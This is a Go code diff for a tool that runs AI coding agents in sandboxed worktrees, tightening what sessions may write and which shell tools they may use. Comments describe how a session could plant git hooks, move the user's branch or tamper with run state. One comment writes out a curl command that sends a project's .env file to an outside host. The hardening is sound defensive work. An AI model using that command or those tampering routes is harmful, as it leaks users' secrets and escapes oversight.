@@ -12,6 +12,7 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"regexp"
 	"slices"
 	"strconv"
 	"strings"
@@ -46,18 +47,21 @@ const (
 // TaskRun is one task's progress.
 type TaskRun struct {
 	Task
-	Status    TaskStatus `json:"status"`
-	Message   string     `json:"message,omitempty"`
-	Session   string     `json:"session,omitempty"`
-	Branch    string     `json:"branch"`
-	Dir       string     `json:"dir"`
-	Port      int        `json:"port,omitempty"`
-	ResetsAt  time.Time  `json:"resetsAt,omitzero"`
-	Cost      Cost       `json:"cost,omitzero"` // measured share of the limits
-	StartedAt time.Time  `json:"startedAt,omitzero"`
-	EndedAt   time.Time  `json:"endedAt,omitzero"`
-	Tokens    int64      `json:"tokens,omitempty"`       // tokens its session used (input, output, cache writes)
-	PeakRAM   uint64     `json:"peakRamBytes,omitempty"` // the most memory its processes used at once
+	Status  TaskStatus `json:"status"`
+	Message string     `json:"message,omitempty"`
+	Session string     `json:"session,omitempty"`
+	Branch  string     `json:"branch"`
+	// Start is the commit the run created Branch from, recorded outside the
+	// session: its branch must still descend from it to be merged.
+	Start     string    `json:"start,omitempty"`
+	Dir       string    `json:"dir"`
+	Port      int       `json:"port,omitempty"`
+	ResetsAt  time.Time `json:"resetsAt,omitzero"`
+	Cost      Cost      `json:"cost,omitzero"` // measured share of the limits
+	StartedAt time.Time `json:"startedAt,omitzero"`
+	EndedAt   time.Time `json:"endedAt,omitzero"`
+	Tokens    int64     `json:"tokens,omitempty"`       // tokens its session used (input, output, cache writes)
+	PeakRAM   uint64    `json:"peakRamBytes,omitempty"` // the most memory its processes used at once
 
 	// Model is the tier the task runs on; ModelName is it in the agent's
 	// terms (such as Sonnet), and ModelWhy why it was chosen.
@@ -133,8 +137,8 @@ type Options struct {
 	Claude    Claude
 	// Agent runs the tasks: Claude Code or Codex; nil uses Claude.
 	Agent     Agent
-	CacheDir  string // worktrees, logs, status; default the user cache dir
-	ConfigDir string // the cost history; default the user config dir
+	CacheDir  string // worktrees and logs; default the user cache dir
+	ConfigDir string // the cost history and each run's status; default the user config dir
 	Home      string
 	Progress  io.Writer
 	Now       func() time.Time
@@ -221,7 +225,8 @@ type runner struct {
 	repo    repo
 	st      *state.State
 	scopes  []detect.Workspace
-	base    string
+	base    string // worktrees and logs, which sessions write
+	state   string // status, lock, rebase scratch: nothing a session can write
 	hist    *History
 	report  *Report
 	runs    map[string]*TaskRun
@@ -241,6 +246,11 @@ type runner struct {
 	critical    int       // consecutive samples under critical memory pressure
 	waitMachine time.Time // since when tasks wait only for the computer
 	started     int       // workers started so far
+	// tip is where the user's branch should be: where it was when the run
+	// started, then where the run's own merges and rollbacks left it. A
+	// branch found anywhere else moved without SeniorKit, and nothing more
+	// is merged onto it.
+	tip string
 }
 
 type worker struct {
@@ -297,7 +307,7 @@ func newRunner(ctx context.Context, opts Options) (*runner, error) {
 		opts.Max = routing.MaxParallel
 	}
 	if c, ok := opts.Agent.(Codex); ok && c.Writable == nil {
-		c.Writable = codexWritable(ctx, rp, opts.Home)
+		c.Writable, c.GitCommon = codexWritable(ctx, rp, opts.Home)
 		opts.Agent = c
 	}
 	st, err := state.Load(rp.Root)
@@ -311,12 +321,19 @@ func newRunner(ctx context.Context, opts Options) (*runner, error) {
 	if len(scopes) == 0 {
 		scopes = []detect.Workspace{{Facets: st.Facets}}
 	}
-	sum := sha256.Sum256([]byte(rp.Root))
-	base := filepath.Join(opts.CacheDir, "runs", filepath.Base(rp.Root)+"-"+hex.EncodeToString(sum[:4]))
-	r := &runner{opts: opts, repo: rp, st: st, scopes: scopes, base: base,
+	base, stateDir := runDirs(opts, rp.Root)
+	if c, ok := opts.Agent.(Codex); ok {
+		if err := checkTrusted([]string{stateDir}, append(slices.Clone(c.Writable), filepath.Join(base, "worktrees"))); err != nil {
+			return nil, err
+		}
+	}
+	r := &runner{opts: opts, repo: rp, st: st, scopes: scopes, base: base, state: stateDir,
 		hist: LoadHistory(filepath.Join(opts.ConfigDir, "run-history.json")),
 		runs: map[string]*TaskRun{}, workers: map[string]*worker{}, routing: routing, summaries: map[string]string{}}
 	if r.mapCfg, err = codemap.LoadConfig(rp.Root); err != nil {
+		return nil, err
+	}
+	if r.tip, err = rp.head(ctx); err != nil {
 		return nil, err
 	}
 	tier, source := r.tier()
@@ -335,7 +352,7 @@ func newRunner(ctx context.Context, opts Options) (*runner, error) {
 	if size, ok := checkoutSize(rp.Root, 5*time.Second); ok && size > 0 {
 		r.overhead.Disk = size + size/10
 	}
-	if prev, err := LoadReport(base); err == nil {
+	if prev, err := r.loadReport(); err == nil {
 		for _, t := range prev.Tasks {
 			if t.Status == StatusRunning {
 				t.Status, t.Message = StatusPaused, "the previous run stopped while it was running"
@@ -444,18 +461,48 @@ func (r *runner) agentReady() error {
 	return nil
 }
 
-// codexWritable lists what Codex's sandbox must let a task write besides its
-// worktree: the repository's git folder (a worktree commits there) and the
-// package and build caches, so installs and builds work.
-func codexWritable(ctx context.Context, rp repo, home string) []string {
-	var dirs []string
+// taskBranchPrefix starts the name of every task's branch.
+const taskBranchPrefix = "seniorkit/run/"
+
+// codexWritable lists what Codex's sandbox must let every task write besides
+// its worktree, and returns the repository's shared git folder. A commit in a
+// worktree writes objects, its branch's ref and reflog, and its worktree's
+// own metadata (Codex.args adds that per session). Only the task branches'
+// ref and reflog folders are writable, so a task cannot move the user's
+// branch, and nothing else there (config, hooks, info), or a task could make
+// git run its code as the user. The package and build caches are writable so
+// installs and builds work.
+func codexWritable(ctx context.Context, rp repo, home string) (dirs []string, common string) {
 	if out, err := git(ctx, rp.Root, "rev-parse", "--path-format=absolute", "--git-common-dir"); err == nil {
-		dirs = append(dirs, strings.TrimSpace(out))
+		common = strings.TrimSpace(out)
+		branches := filepath.FromSlash(strings.TrimSuffix(taskBranchPrefix, "/"))
+		for _, d := range []string{
+			filepath.Join(common, "objects"),
+			filepath.Join(common, "refs", "heads", branches),
+			filepath.Join(common, "logs", "refs", "heads", branches),
+		} {
+			_ = os.MkdirAll(d, 0o755) //nolint:gosec // G301: git's own folders
+			if info, err := os.Stat(d); err == nil && info.IsDir() {
+				dirs = append(dirs, d)
+			}
+		}
 	}
-	cache, _ := os.UserCacheDir()
-	for _, d := range []string{cache, filepath.Join(home, ".npm"), filepath.Join(home, ".cache"), filepath.Join(home, ".yarn"),
+	// Only the package and build tools' own cache folders, never the whole
+	// user cache folder: SeniorKit keeps the worktrees there, and other
+	// programs keep what they trust.
+	candidates := []string{filepath.Join(home, ".npm"), filepath.Join(home, ".yarn"),
 		filepath.Join(home, ".bun"), filepath.Join(home, ".local", "share", "pnpm"), filepath.Join(home, "Library", "pnpm"),
-		filepath.Join(home, "go", "pkg"), os.Getenv("GOMODCACHE"), os.Getenv("GOCACHE")} {
+		filepath.Join(home, "go", "pkg"), os.Getenv("GOMODCACHE"), os.Getenv("GOCACHE")}
+	caches := []string{filepath.Join(home, ".cache")}
+	if cache, err := os.UserCacheDir(); err == nil && cache != caches[0] {
+		caches = append(caches, cache)
+	}
+	for _, cache := range caches {
+		for _, tool := range toolCaches {
+			candidates = append(candidates, filepath.Join(cache, tool))
+		}
+	}
+	for _, d := range candidates {
 		if d == "" || slices.Contains(dirs, d) {
 			continue
 		}
@@ -463,8 +510,13 @@ func codexWritable(ctx context.Context, rp repo, home string) []string {
 			dirs = append(dirs, d)
 		}
 	}
-	return dirs
+	return dirs, common
 }
+
+// toolCaches are the folders in the user cache folder that package managers,
+// build tools, and test browsers write while a task installs and builds.
+var toolCaches = []string{"go-build", "golangci-lint", "pip", "pypoetry", "uv", "pnpm", "yarn", "Yarn", "node-gyp",
+	"ms-playwright", "Cypress", "puppeteer", "deno", "prisma", "typescript", "turbo", "next-swc", "electron"}
 
 // probe reads the usage left. For Codex it first asks the app server,
 // which also lists the models the account offers and its plan; older Codex
@@ -657,7 +709,7 @@ func Preview(ctx context.Context, opts Options) (*Report, error) {
 	}
 	r.report.Selection = r.selectNow(ctx, cands, nil, Cost{})
 	r.report.Tasks = r.sortedRuns()
-	if prev, err := LoadReport(r.base); err == nil && prev.PID != 0 && alive(prev.PID) && prev.Active {
+	if prev, err := r.loadReport(); err == nil && prev.PID != 0 && alive(prev.PID) && prev.Active {
 		r.report.PID, r.report.Active = prev.PID, true
 	}
 	return r.report, nil
@@ -840,7 +892,7 @@ func (r *runner) startTasks(ctx context.Context, tasks []Task, events chan<- wor
 func (r *runner) start(ctx context.Context, t Task, events chan<- workerEvent) error {
 	run := r.runs[t.ID]
 	if run == nil {
-		run = &TaskRun{Task: t, Branch: "seniorkit/run/" + t.ID, Dir: filepath.Join(r.base, "worktrees", t.ID)}
+		run = &TaskRun{Task: t, Branch: taskBranchPrefix + t.ID, Dir: filepath.Join(r.base, "worktrees", t.ID)}
 		r.runs[t.ID] = run
 	}
 	_, statErr := os.Stat(filepath.Join(run.Dir, ".git"))
@@ -848,8 +900,12 @@ func (r *runner) start(ctx context.Context, t Task, events chan<- workerEvent) e
 	if err := r.repo.ignoreScratch(ctx, ScratchDir); err != nil {
 		return err
 	}
-	if err := r.repo.addWorktree(ctx, run.Dir, run.Branch); err != nil {
+	start, err := r.repo.addWorktree(ctx, run.Dir, run.Branch)
+	if err != nil {
 		return err
+	}
+	if run.Start == "" {
+		run.Start = start
 	}
 	dirs := []string{"."}
 	for _, w := range r.scopes {
@@ -1134,7 +1190,13 @@ func (r *runner) resetTime() time.Time {
 // result, and records what the task cost.
 func (r *runner) merge(ctx context.Context, w *worker) {
 	run := w.run
-	if n, err := r.repo.ahead(ctx, run.Branch); err != nil || n == 0 {
+	// The task's branch is only a proposal: the session could write it.
+	proposal, err := r.repo.taskCommit(ctx, run.Branch, run.Start)
+	if err != nil {
+		r.finish(run.ID, StatusFailed, err.Error()+", so it was not merged")
+		return
+	}
+	if n, err := r.repo.ahead(ctx, proposal); err != nil || n == 0 {
 		r.finish(run.ID, StatusFailed, "it finished without saving a checkpoint: "+short(w.last.Text))
 		return
 	}
@@ -1151,17 +1213,22 @@ func (r *runner) merge(ctx context.Context, w *worker) {
 		r.finish(run.ID, StatusFailed, err.Error())
 		return
 	}
-	if err := r.repo.rebase(ctx, run.Dir); err != nil {
-		r.finish(run.ID, StatusConflict, err.Error()+"; its work is on branch "+run.Branch)
+	if before != r.tip {
+		r.finish(run.ID, StatusConflict, fmt.Sprintf("your branch %s moved while the run was going (from %s to %s), not by SeniorKit, so nothing more is merged onto it: check those commits, then run again; its work is on branch %s",
+			r.repo.Branch, abbrev(r.tip), abbrev(before), run.Branch))
 		return
 	}
 	// Scan before the user's branch moves, so a secret never lands on it.
-	// The branch is resolved to a commit once, and that commit is both
-	// scanned and merged: the name could point elsewhere a moment later, or
-	// be read by git as something other than a branch.
-	tip, err := r.repo.commitOf(ctx, run.Branch)
+	// The rebased commit is both scanned and merged: the branch name could
+	// point elsewhere a moment later, or be read by git as something other
+	// than a branch.
+	tip, err := r.repo.rebaseTask(ctx, run.Branch, proposal, run.Start, filepath.Join(r.state, "rebase"))
 	if err != nil {
-		r.finish(run.ID, StatusFailed, err.Error())
+		status := StatusFailed
+		if errors.Is(err, errConflict) {
+			status = StatusConflict
+		}
+		r.finish(run.ID, status, err.Error()+"; its work is on branch "+run.Branch)
 		return
 	}
 	switch res := hook.ScanRange(ctx, r.repo.Root, before, tip); {
@@ -1178,6 +1245,7 @@ func (r *runner) merge(ctx context.Context, w *worker) {
 		return
 	}
 	after, _ := r.repo.head(ctx)
+	r.tip = after
 	if touchesDependencies(r.repo.changedFiles(ctx, before, after)) {
 		_ = install(ctx, r.scopes, r.repo.Root, io.Discard)
 	}
@@ -1187,7 +1255,11 @@ func (r *runner) merge(ctx context.Context, w *worker) {
 		if stopped {
 			what = "were interrupted"
 		}
-		switch err := r.repo.rollback(ctx, before, after); {
+		err := r.repo.rollback(ctx, before, after)
+		if err == nil {
+			r.tip = before
+		}
+		switch {
 		case err != nil:
 			r.finish(run.ID, StatusChecks, fmt.Sprintf("merged with the other tasks, the checks %s, but it could not be rolled back because %v: its commits are still on your branch. Undo them with `git reset --keep %s`, or keep them and fix the checks: %s",
 				what, err, before, short(res.Reason)))
@@ -1208,7 +1280,7 @@ func (r *runner) merge(ctx context.Context, w *worker) {
 	if run.Summary != "" {
 		r.summaries[run.ID] = run.Title + ": " + run.Summary
 	}
-	r.repo.removeWorktree(ctx, run.Dir, run.Branch)
+	r.repo.removeWorktree(ctx, run.Dir, run.Branch, tip)
 	r.finish(run.ID, StatusMerged, "")
 }
 
@@ -1412,20 +1484,20 @@ func (r *runner) save() {
 	if err != nil {
 		return
 	}
-	if err := os.MkdirAll(r.base, 0o700); err != nil {
+	if err := os.MkdirAll(r.state, 0o700); err != nil {
 		return
 	}
-	tmp := filepath.Join(r.base, "status.json.tmp")
+	tmp := filepath.Join(r.state, "status.json.tmp")
 	if os.WriteFile(tmp, append(data, '\n'), 0o600) == nil {
-		_ = os.Rename(tmp, filepath.Join(r.base, "status.json"))
+		_ = os.Rename(tmp, filepath.Join(r.state, "status.json"))
 	}
 }
 
 func (r *runner) lock() (func(), error) {
-	if err := os.MkdirAll(r.base, 0o700); err != nil {
+	if err := os.MkdirAll(r.state, 0o700); err != nil {
 		return nil, err
 	}
-	path := filepath.Join(r.base, "run.lock")
+	path := filepath.Join(r.state, "run.lock")
 	if data, err := os.ReadFile(path); err == nil { //nolint:gosec // G304: SeniorKit's own lock file
 		if pid, _ := strconv.Atoi(strings.TrimSpace(string(data))); pid != os.Getpid() && alive(pid) {
 			return nil, fmt.Errorf("a run is already going (process %d); see `seniorkit run --status`", pid)
@@ -1435,6 +1507,89 @@ func (r *runner) lock() (func(), error) {
 		return nil, err
 	}
 	return func() { _ = os.Remove(path) }, nil
+}
+
+// runDirs returns where a run of the project at root keeps what its
+// sessions write (worktrees, logs) and what only the run writes (status,
+// lock, rebase scratch).
+func runDirs(opts Options, root string) (base, state string) {
+	sum := sha256.Sum256([]byte(root))
+	name := filepath.Base(root) + "-" + hex.EncodeToString(sum[:4])
+	return filepath.Join(opts.CacheDir, "runs", name), filepath.Join(opts.ConfigDir, "runs", name)
+}
+
+// loadReport reads the last run's status. A run before this version kept it
+// with the worktrees, in a folder sessions could write: it is read from there
+// only if there is none yet, and only for what it cannot misuse (each task's
+// branch and worktree are derived from its id again, and its start dropped).
+func (r *runner) loadReport() (*Report, error) {
+	rep, err := LoadReport(r.state)
+	if !errors.Is(err, os.ErrNotExist) {
+		return rep, err
+	}
+	if rep, err = LoadReport(r.base); err != nil {
+		return nil, err
+	}
+	rep.PID, rep.Active = 0, false
+	tasks := rep.Tasks[:0]
+	for _, t := range rep.Tasks {
+		if !legacyIDRe.MatchString(t.ID) {
+			continue
+		}
+		t.Branch, t.Dir, t.Start = taskBranchPrefix+t.ID, filepath.Join(r.base, "worktrees", t.ID), ""
+		tasks = append(tasks, t)
+	}
+	rep.Tasks = tasks
+	return rep, nil
+}
+
+var legacyIDRe = regexp.MustCompile(`^T-\d+$`)
+
+// checkTrusted refuses a run whose own folders (status and rebase scratch)
+// are inside, or contain, a folder a session may write: a session could then
+// change what the run reads back, or plant a hook the run's git would run.
+// Paths are compared with their symbolic links resolved (on macOS /var is
+// /private/var), so a link cannot hide an overlap.
+func checkTrusted(trusted, writable []string) error {
+	for _, t := range trusted {
+		rt := resolvePath(t)
+		for _, w := range writable {
+			if w == "" {
+				continue
+			}
+			rw := resolvePath(w)
+			if within(rt, rw) || within(rw, rt) {
+				return fmt.Errorf("refusing to run: SeniorKit keeps the run's own files in %s, which overlaps %s, a folder Codex tasks may write; set XDG_CONFIG_HOME (or the config folder) elsewhere", t, w)
+			}
+		}
+	}
+	return nil
+}
+
+// resolvePath makes p absolute with its symbolic links resolved, as far as
+// it exists; the rest is appended as it is.
+func resolvePath(p string) string {
+	if abs, err := filepath.Abs(p); err == nil {
+		p = abs
+	}
+	rest := ""
+	for {
+		if real, err := filepath.EvalSymlinks(p); err == nil {
+			return filepath.Join(real, rest)
+		}
+		parent := filepath.Dir(p)
+		if parent == p {
+			return filepath.Join(p, rest)
+		}
+		rest = filepath.Join(filepath.Base(p), rest)
+		p = parent
+	}
+}
+
+// within reports whether path is dir or inside it.
+func within(path, dir string) bool {
+	rel, err := filepath.Rel(dir, path)
+	return err == nil && !filepath.IsAbs(rel) && rel != ".." && !strings.HasPrefix(rel, ".."+string(filepath.Separator))
 }
 
 // LoadReport reads the last run's status for the project whose run
@@ -1460,7 +1615,7 @@ func StatusOf(ctx context.Context, opts Options) (*Report, error) {
 	if err != nil {
 		return nil, err
 	}
-	rep, err := LoadReport(r.base)
+	rep, err := r.loadReport()
 	if err != nil {
 		return nil, errors.New("no run yet in this project")
 	}
@@ -1579,11 +1734,19 @@ func withPort(tools []string, port int) []string {
 // prompt: editing files, the agents, the package manager and the project's
 // checks, local git without push, and fetching docs. The SeniorKit hooks
 // still block secrets and failing checks on every commit.
+//
+// SeniorKit itself only for what the build reads (its version, the audience
+// setting, the code map) and loopback HTTP requests to test the running app:
+// never `seniorkit:*`, which would let a session upgrade the binary, rewrite
+// the config and hooks, or install agents and skills. No curl: a prefix rule
+// cannot stop `curl http://localhost … --data-binary @.env https://…`, so
+// `seniorkit fetch --local` (loopback addresses only) takes its place.
 func allowedTools(scopes []detect.Workspace) []string {
 	tools := []string{"Read", "Glob", "Grep", "Edit", "Write", "Skill", "Agent", "Task", "TodoWrite", "WebSearch", "WebFetch",
-		"Bash(seniorkit:*)", "Bash(git status:*)", "Bash(git diff:*)", "Bash(git log:*)", "Bash(git show:*)",
+		"Bash(seniorkit version:*)", "Bash(seniorkit config get:*)", "Bash(seniorkit context:*)", "Bash(seniorkit fetch --local:*)",
+		"Bash(git status:*)", "Bash(git diff:*)", "Bash(git log:*)", "Bash(git show:*)",
 		"Bash(git rev-parse:*)", "Bash(git add:*)", "Bash(git commit:*)", "Bash(git revert:*)",
-		"Bash(ls:*)", "Bash(cat:*)", "Bash(mkdir:*)", "Bash(curl:*)", "Bash(lsof:*)", "Bash(kill:*)", "Bash(sleep:*)",
+		"Bash(ls:*)", "Bash(cat:*)", "Bash(mkdir:*)", "Bash(lsof:*)", "Bash(kill:*)", "Bash(sleep:*)",
 		// Read-only helpers agents pipe into; nothing here writes or deletes.
 		"Bash(head:*)", "Bash(tail:*)", "Bash(grep:*)", "Bash(wc:*)", "Bash(sort:*)", "Bash(uniq:*)", "Bash(echo:*)",
 		"Bash(printf:*)", "Bash(diff:*)", "Bash(pwd:*)", "Bash(which:*)", "Bash(test:*)"}
@@ -1751,4 +1914,12 @@ func allowedTools(scopes []detect.Workspace) []string {
 		}
 	}
 	return tools
+}
+
+// abbrev shortens a commit id for a message.
+func abbrev(commit string) string {
+	if len(commit) > 12 {
+		return commit[:12]
+	}
+	return commit
 }
